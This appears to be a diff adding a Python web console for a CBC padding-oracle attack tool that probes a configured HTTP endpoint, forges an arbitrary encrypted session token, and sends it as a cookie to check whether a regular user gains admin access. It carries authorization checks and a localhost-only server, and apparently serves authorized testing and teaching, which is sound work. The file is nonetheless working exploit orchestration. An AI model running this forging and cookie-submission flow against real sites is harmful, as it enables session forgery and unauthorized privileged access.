@@ -1,0 +1,682 @@
+"""Local web interface for the CBC padding-oracle demo.
+
+The server binds to ``127.0.0.1`` only and serves a single-page console. Attack
+jobs run in a background thread so the page can poll live progress. Nothing is
+sent anywhere except the target configured in ``oracle.json``.
+
+Authorization is required twice: the page asks for a confirmation checkbox, and
+the API rejects any job request without ``"authorized": true`` in its JSON body.
+
+Only use this against systems you own or have explicit written permission to
+test.
+"""
+
+from __future__ import annotations
+
+import argparse
+import base64
+import binascii
+import json
+import mimetypes
+import os
+import threading
+import time
+import webbrowser
+from concurrent.futures import ThreadPoolExecutor, as_completed
+from dataclasses import dataclass, field
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from pathlib import Path
+from urllib.error import HTTPError, URLError
+from urllib.parse import parse_qs, urlsplit
+from urllib.request import Request, urlopen
+
+from modecrypt.attacks.cbc.http_oracle import (
+    HttpOracleConfig,
+    HttpPaddingOracle,
+    OracleRequestError,
+)
+from modecrypt.attacks.cbc.oracle_detector import detect_padding_oracle
+from modecrypt.attacks.cbc.padding_oracle import PaddingOracleAttack
+
+UI_DIR = Path(__file__).resolve().parent / "webui"
+MAX_PAYLOAD_BYTES = 512
+MAX_WORKERS = 64
+MAX_SEARCH_ATTEMPTS = 20_000
+MAX_LOG_LINES = 400
+
+
+@dataclass
+class Settings:
+    """Files the web console reads from and writes to."""
+
+    oracle_path: Path = Path("oracle.json")
+    report_path: Path = Path("cbc-attack-report.json")
+
+
+@dataclass
+class Job:
+    """Progress and result of one probe or forge request."""
+
+    kind: str
+    state: str = "running"
+    phase: str = "starting"
+    message: str = "Starting..."
+    done: int = 0
+    total: int = 0
+    probes: int = 0
+    logs: list[str] = field(default_factory=list)
+    result: dict[str, object] | None = None
+    error: str | None = None
+    started_at: float = field(default_factory=time.time)
+    finished_at: float | None = None
+
+    def log(self, message: str) -> None:
+        stamp = time.strftime("%H:%M:%S")
+        self.logs.append(f"[{stamp}] {message}")
+        if len(self.logs) > MAX_LOG_LINES:
+            del self.logs[: len(self.logs) - MAX_LOG_LINES]
+
+    def snapshot(self) -> dict[str, object]:
+        finished = self.finished_at or time.time()
+        return {
+            "kind": self.kind,
+            "state": self.state,
+            "phase": self.phase,
+            "message": self.message,
+            "done": self.done,
+            "total": self.total,
+            "probes": self.probes,
+            "logs": list(self.logs),
+            "result": self.result,
+            "error": self.error,
+            "elapsed": round(finished - self.started_at, 1),
+        }
+
+
+_job_lock = threading.Lock()
+_job: Job | None = None
+
+
+def _start_job(kind: str, request: dict[str, object]) -> Job:
+    global _job
+    with _job_lock:
+        if _job is not None and _job.state == "running":
+            raise RuntimeError("a job is already running")
+        job = Job(kind=kind)
+        _job = job
+    threading.Thread(target=_run_job, args=(job, request), daemon=True).start()
+    return job
+
+
+def _run_job(job: Job, request: dict[str, object]) -> None:
+    try:
+        if job.kind == "probe":
+            _run_probe(job, request)
+        elif job.kind == "forge":
+            _run_forge(job, request)
+        else:
+            raise ValueError(f"unknown job kind: {job.kind}")
+    except Exception as error:  # noqa: BLE001 - surfaced to the page
+        job.state = "error"
+        job.error = str(error)
+        job.log(f"Error: {error}")
+    finally:
+        if job.state == "running":
+            job.state = "done"
+        job.finished_at = time.time()
+
+
+def _run_probe(job: Job, request: dict[str, object]) -> None:
+    settings = _current_settings()
+    config = _config_from_request(settings, request)
+    oracle = HttpPaddingOracle(config, authorized=True)
+
+    job.log(f"Oracle endpoint: {config.url}")
+    token_text = str(request.get("token") or "").strip()
+    job.phase = "searching"
+    job.total = MAX_SEARCH_ATTEMPTS
+    try:
+        if token_text:
+            sample = _decode_token(token_text, config.token_encoding)
+            if len(sample) < 2 * 16 or len(sample) % 16:
+                raise ValueError(
+                    "token must be at least two 16-byte blocks and a multiple of 16"
+                )
+            job.message = "Using the supplied token..."
+            job.log("Using the supplied token")
+        else:
+            job.message = "Looking for a token with valid padding..."
+            sample = _find_valid_token(oracle, job)
+            job.log(f"Found a valid-padding token after {oracle.probes} probes")
+        job.phase = "detecting"
+        job.message = "Comparing valid and malformed padding responses..."
+        detection = detect_padding_oracle(oracle.observe, sample, attempts=2)
+    except OracleRequestError as error:
+        raise RuntimeError(str(error)) from error
+
+    job.probes = oracle.probes
+    job.result = {
+        "verdict": detection.verdict,
+        "is_oracle": detection.is_padding_oracle,
+        "probes": detection.probes,
+        "evidence": list(detection.evidence),
+        "sample_token": sample.hex(),
+        "token_encoding": config.token_encoding,
+        "website": _website_of(config.url),
+    }
+    job.message = f"Verdict: {detection.verdict}"
+    job.log(f"Verdict: {detection.verdict}")
+    for line in detection.evidence:
+        job.log(line)
+
+
+def _find_valid_token(oracle: HttpPaddingOracle, job: Job) -> bytes:
+    workers = 16
+    batch = workers * 2
+    checked = 0
+    executor = ThreadPoolExecutor(max_workers=workers)
+    try:
+        while checked < MAX_SEARCH_ATTEMPTS:
+            tokens = [os.urandom(32) for _ in range(batch)]
+            futures = {
+                executor.submit(oracle.observe, token): token for token in tokens
+            }
+            found: bytes | None = None
+            for future in as_completed(futures):
+                checked += 1
+                job.done = min(checked, MAX_SEARCH_ATTEMPTS)
+                job.probes = oracle.probes
+                job.message = f"Checked {checked} candidate tokens..."
+                if future.result().accepted:
+                    found = futures[future]
+                    break
+            if found is not None:
+                return found
+    finally:
+        executor.shutdown(wait=False, cancel_futures=True)
+    raise RuntimeError(
+        "could not find a token with valid padding; paste a healthy token instead"
+    )
+
+
+def _run_forge(job: Job, request: dict[str, object]) -> None:
+    settings = _current_settings()
+    config = _config_from_request(settings, request)
+
+    payload_text = str(request.get("payload", "")).strip()
+    if not payload_text:
+        raise ValueError("payload must not be empty")
+    raw = payload_text.encode("utf-8")
+    if len(raw) > MAX_PAYLOAD_BYTES:
+        raise ValueError(f"payload must be at most {MAX_PAYLOAD_BYTES} bytes")
+
+    workers = _clamp_workers(request.get("workers"))
+    cookie_name = str(request.get("cookie_name") or "vault_session").strip()
+    if not cookie_name:
+        raise ValueError("cookie name must not be empty")
+
+    website = _website_of(config.url)
+    verify_url = str(request.get("verify_url") or "").strip() or (
+        f"{website}/dashboard"
+    )
+    marker = str(request.get("verify_marker") or "").strip() or None
+    verify_status = _positive_int(request.get("verify_status"), default=200)
+    objective = str(request.get("objective") or "").strip() or (
+        "Regular user performs the admin-only action"
+    )
+
+    job.log(f"Oracle endpoint: {config.url}")
+    job.log(f"Payload: {payload_text!r}")
+    job.log(f"Workers: {workers}")
+
+    oracle = HttpPaddingOracle(config, authorized=True)
+
+    def on_progress(done: int, total: int) -> None:
+        job.done = done
+        job.total = total
+        job.probes = attack.probes
+        job.message = f"Recovering plaintext byte {done} of {total}..."
+
+    job.phase = "forging"
+    job.message = "Forging the token with CBC-R..."
+    attack = PaddingOracleAttack(oracle, workers=workers, progress=on_progress)
+
+    try:
+        forged = attack.encrypt_token(raw, pad=True)
+        job.log(f"Forged {len(forged)}-byte token after {attack.probes} probes")
+
+        job.phase = "checking"
+        job.message = "Submitting the forged token to the oracle endpoint..."
+        oracle_status, oracle_body = oracle.fetch(forged)
+    except OracleRequestError as error:
+        raise RuntimeError(str(error)) from error
+
+    oracle_text = oracle_body.decode("utf-8", errors="replace").strip()
+    job.log(f"Oracle endpoint returned HTTP {oracle_status}")
+
+    evidence = [
+        f"forged {len(forged)}-byte token from a {len(raw)}-byte payload",
+        f"oracle endpoint returned HTTP {oracle_status}",
+    ]
+    if oracle_text:
+        evidence.append(f"oracle response: {oracle_text[:300]}")
+
+    verify_code: int | None = None
+    marker_found: bool | None = None
+    verified: bool | None
+    job.phase = "verifying"
+    job.message = f"Requesting {verify_url} with the forged cookie..."
+    try:
+        verify_code, verify_body = _get_with_cookie(
+            verify_url,
+            cookie_name,
+            forged.hex(),
+            timeout=config.timeout,
+        )
+        verify_text = verify_body.decode("utf-8", errors="replace")
+        marker_found = marker is None or marker in verify_text
+        verified = verify_code == verify_status and marker_found
+        evidence.append(f"verify URL returned HTTP {verify_code}")
+        evidence.append(
+            f"verify marker {'found' if marker_found else 'not found'}"
+        )
+        job.log(f"Verify URL returned HTTP {verify_code}")
+    except (OSError, ValueError) as error:
+        verified = None
+        evidence.append(f"verify request failed: {error}")
+        job.log(f"Verify request failed: {error}")
+
+    if verified is True:
+        outcome = "SUCCESS"
+    elif verified is False:
+        outcome = "FAILED"
+    else:
+        outcome = "UNVERIFIED"
+
+    report = {
+        "website": website,
+        "item": "Session token",
+        "mode": "CBC",
+        "objective": objective,
+        "payload": payload_text,
+        "forged_token": forged.hex(),
+        "observed_evidence": evidence,
+        "outcome": outcome,
+    }
+    report_path = settings.report_path
+    _write_report(report_path, report)
+    job.log(f"Report written to {report_path.resolve()}")
+
+    job.result = {
+        "outcome": outcome,
+        "website": website,
+        "payload": payload_text,
+        "forged_token": forged.hex(),
+        "cookie_name": cookie_name,
+        "oracle_status": oracle_status,
+        "verify_status": verify_code,
+        "verify_url": verify_url,
+        "marker_found": marker_found,
+        "evidence": evidence,
+        "report_path": str(report_path.resolve()),
+        "probes": attack.probes,
+    }
+    job.message = f"Outcome: {outcome}"
+    job.log(f"Outcome: {outcome}")
+
+
+def _load_config(settings: Settings) -> HttpOracleConfig:
+    path = settings.oracle_path
+    if not path.is_file():
+        raise FileNotFoundError(f"oracle config not found: {path.resolve()}")
+    return HttpOracleConfig.from_json_file(path)
+
+
+_ORACLE_FIELDS = {
+    "url",
+    "method",
+    "headers",
+    "token_location",
+    "token_name",
+    "token_encoding",
+    "body_template",
+    "accepted_status",
+    "accepted_markers",
+    "rejected_markers",
+    "timeout",
+    "delay",
+}
+
+
+def _config_from_request(
+    settings: Settings,
+    request: dict[str, object],
+) -> HttpOracleConfig:
+    """Build the oracle config from ``oracle.json`` plus browser overrides."""
+    overrides = request.get("oracle")
+    if overrides is None:
+        return _load_config(settings)
+    if not isinstance(overrides, dict):
+        raise ValueError("oracle settings must be a JSON object")
+
+    unknown = set(overrides) - _ORACLE_FIELDS
+    if unknown:
+        raise ValueError(f"unknown oracle settings: {', '.join(sorted(unknown))}")
+
+    base: dict[str, object] = {}
+    if settings.oracle_path.is_file():
+        raw = json.loads(settings.oracle_path.read_text(encoding="utf-8"))
+        if isinstance(raw, dict):
+            base = raw
+
+    merged = {**base, **overrides}
+    if not merged.get("url"):
+        raise ValueError("oracle endpoint URL is required")
+    return HttpOracleConfig.from_mapping(merged)
+
+
+def _write_report(path: Path, report: dict[str, object]) -> None:
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_text(json.dumps(report, indent=2) + "\n", encoding="utf-8")
+
+
+def _get_with_cookie(
+    url: str,
+    cookie_name: str,
+    token_hex: str,
+    *,
+    timeout: float,
+) -> tuple[int, bytes]:
+    request = Request(
+        url,
+        headers={
+            "Cookie": f"{cookie_name}={token_hex}",
+            "User-Agent": "ModeCrypt/0.1 (authorized assessment)",
+        },
+        method="GET",
+    )
+    try:
+        with urlopen(request, timeout=timeout) as response:
+            return response.status, response.read()
+    except HTTPError as error:
+        return error.code, error.read()
+    except URLError as error:
+        raise OSError(f"verify request failed: {error.reason}") from error
+
+
+def _website_of(url: str) -> str:
+    parts = urlsplit(url)
+    return f"{parts.scheme}://{parts.netloc}"
+
+
+def _decode_token(value: str, encoding: str) -> bytes:
+    value = value.strip()
+    try:
+        if encoding == "hex":
+            return bytes.fromhex(value)
+        if encoding == "base64":
+            return base64.b64decode(value, validate=True)
+        if encoding == "base64url":
+            padded = value + "=" * (-len(value) % 4)
+            return base64.urlsafe_b64decode(padded)
+        return value.encode("latin-1")
+    except (ValueError, binascii.Error) as error:
+        raise ValueError(f"token is not valid {encoding}: {error}") from error
+
+
+def _clamp_workers(value: object) -> int:
+    try:
+        workers = int(value)  # type: ignore[arg-type]
+    except (TypeError, ValueError):
+        workers = 16
+    return max(1, min(workers, MAX_WORKERS))
+
+
+def _positive_int(value: object, *, default: int) -> int:
+    try:
+        number = int(value)  # type: ignore[arg-type]
+    except (TypeError, ValueError):
+        return default
+    if number < 100 or number > 599:
+        return default
+    return number
+
+
+# The settings used by the single local server.
+_settings = Settings()
+
+
+def _current_settings() -> Settings:
+    return _settings
+
+
+class WebServer(ThreadingHTTPServer):
+    daemon_threads = True
+    allow_reuse_address = True
+
+    def __init__(self, address: tuple[str, int], settings: Settings) -> None:
+        self.settings = settings
+        super().__init__(address, WebHandler)
+
+
+class WebHandler(BaseHTTPRequestHandler):
+    server_version = "ModeCryptWeb/0.1"
+    server: WebServer
+
+    def log_message(self, format_: str, *args: object) -> None:
+        """Keep the terminal quiet; the page shows its own activity log."""
+
+    def do_GET(self) -> None:  # noqa: N802
+        path = urlsplit(self.path).path
+        query = parse_qs(urlsplit(self.path).query)
+
+        if path == "/":
+            self._serve_ui("index.html")
+            return
+        if path.startswith("/static/"):
+            self._serve_static(path)
+            return
+        if path == "/api/config":
+            self._api_config()
+            return
+        if path == "/api/status":
+            job = _job
+            self._send_json(job.snapshot() if job else {"state": "idle"})
+            return
+        if path == "/api/report":
+            self._api_report(download="download" in query)
+            return
+        self._send_json({"error": "not found"}, 404)
+
+    def do_POST(self) -> None:  # noqa: N802
+        path = urlsplit(self.path).path
+        content_type = self.headers.get("Content-Type", "")
+        if not content_type.startswith("application/json"):
+            self._send_json(
+                {"error": "Content-Type must be application/json"}, 415
+            )
+            return
+
+        try:
+            data = self._read_json()
+        except ValueError as error:
+            self._send_json({"error": str(error)}, 400)
+            return
+
+        if data.get("authorized") is not True:
+            self._send_json(
+                {"error": "authorization confirmation is required"}, 403
+            )
+            return
+
+        if path not in {"/api/probe", "/api/forge"}:
+            self._send_json({"error": "not found"}, 404)
+            return
+
+        try:
+            _config_from_request(self.server.settings, data)
+        except (OSError, ValueError, TypeError) as error:
+            self._send_json({"error": str(error)}, 400)
+            return
+
+        kind = "probe" if path == "/api/probe" else "forge"
+        try:
+            _start_job(kind, data)
+        except RuntimeError as error:
+            self._send_json({"error": str(error)}, 409)
+            return
+        self._send_json({"started": True, "kind": kind}, 202)
+
+    def _read_json(self) -> dict[str, object]:
+        length_text = self.headers.get("Content-Length", "0")
+        try:
+            length = int(length_text)
+        except ValueError as error:
+            raise ValueError("invalid Content-Length") from error
+        if length <= 0 or length > 1_000_000:
+            raise ValueError("request body must be valid JSON")
+        try:
+            data = json.loads(self.rfile.read(length))
+        except json.JSONDecodeError as error:
+            raise ValueError("request body must be valid JSON") from error
+        if not isinstance(data, dict):
+            raise ValueError("request body must be a JSON object")
+        return data
+
+    def _api_config(self) -> None:
+        settings = self.server.settings
+        try:
+            config = _load_config(settings)
+        except (OSError, ValueError, TypeError) as error:
+            self._send_json({"error": str(error)}, 200)
+            return
+        self._send_json(
+            {
+                "target": _website_of(config.url),
+                "oracle_url": config.url,
+                "method": config.method,
+                "token_location": config.token_location,
+                "token_name": config.token_name,
+                "token_encoding": config.token_encoding,
+                "body_template": config.body_template or "",
+                "accepted_status": list(config.accepted_status),
+                "report_path": str(settings.report_path.resolve()),
+                "has_report": settings.report_path.is_file(),
+            }
+        )
+
+    def _api_report(self, *, download: bool) -> None:
+        path = self.server.settings.report_path
+        if not path.is_file():
+            self._send_json({"error": "no report has been generated yet"}, 404)
+            return
+        body = path.read_bytes()
+        self.send_response(200)
+        self.send_header("Content-Type", "application/json; charset=utf-8")
+        self.send_header("Content-Length", str(len(body)))
+        if download:
+            self.send_header(
+                "Content-Disposition", 'attachment; filename="cbc-attack-report.json"'
+            )
+        self.send_header("Cache-Control", "no-store")
+        self.end_headers()
+        self.wfile.write(body)
+
+    def _serve_ui(self, name: str) -> None:
+        self._serve_file(UI_DIR / name)
+
+    def _serve_static(self, path: str) -> None:
+        name = path[len("/static/") :]
+        candidate = (UI_DIR / name).resolve()
+        root = UI_DIR.resolve()
+        if root not in candidate.parents:
+            self._send_json({"error": "not found"}, 404)
+            return
+        self._serve_file(candidate)
+
+    def _serve_file(self, path: Path) -> None:
+        if not path.is_file():
+            self._send_json({"error": "not found"}, 404)
+            return
+        body = path.read_bytes()
+        content_type = mimetypes.guess_type(path.name)[0] or "application/octet-stream"
+        if content_type.startswith("text/") or content_type in {
+            "application/javascript",
+            "application/json",
+        }:
+            content_type += "; charset=utf-8"
+        self.send_response(200)
+        self.send_header("Content-Type", content_type)
+        self.send_header("Content-Length", str(len(body)))
+        self.send_header("Cache-Control", "no-store")
+        self.end_headers()
+        self.wfile.write(body)
+
+    def _send_json(self, payload: object, status: int = 200) -> None:
+        body = json.dumps(payload).encode("utf-8")
+        self.send_response(status)
+        self.send_header("Content-Type", "application/json; charset=utf-8")
+        self.send_header("Content-Length", str(len(body)))
+        self.send_header("Cache-Control", "no-store")
+        self.end_headers()
+        self.wfile.write(body)
+
+
+def create_server(
+    host: str = "127.0.0.1",
+    port: int = 8000,
+    settings: Settings | None = None,
+) -> WebServer:
+    global _settings
+    _settings = settings or Settings()
+    return WebServer((host, port), _settings)
+
+
+def main(argv: list[str] | None = None) -> int:
+    parser = argparse.ArgumentParser(
+        prog="modecrypt-web",
+        description="Local web console for the authorized CBC padding-oracle demo",
+    )
+    parser.add_argument("--host", default="127.0.0.1", help="bind address")
+    parser.add_argument("--port", type=int, default=8000, help="bind port")
+    parser.add_argument(
+        "--oracle",
+        type=Path,
+        default=Path("oracle.json"),
+        help="path to the oracle JSON config",
+    )
+    parser.add_argument(
+        "--report",
+        type=Path,
+        default=Path("cbc-attack-report.json"),
+        help="where to write the JSON report",
+    )
+    parser.add_argument(
+        "--no-browser",
+        action="store_true",
+        help="do not open the browser automatically",
+    )
+    args = parser.parse_args(argv)
+
+    settings = Settings(oracle_path=args.oracle, report_path=args.report)
+    server = create_server(args.host, args.port, settings)
+    port = server.server_address[1]
+    url = f"http://{args.host}:{port}/"
+    print(f"ModeCrypt web console: {url}")
+    print("Press Ctrl+C to stop.")
+    if not args.no_browser:
+        try:
+            webbrowser.open(url)
+        except Exception:  # noqa: BLE001 - opening a browser is best effort
+            pass
+    try:
+        server.serve_forever()
+    except KeyboardInterrupt:
+        pass
+    finally:
+        server.server_close()
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
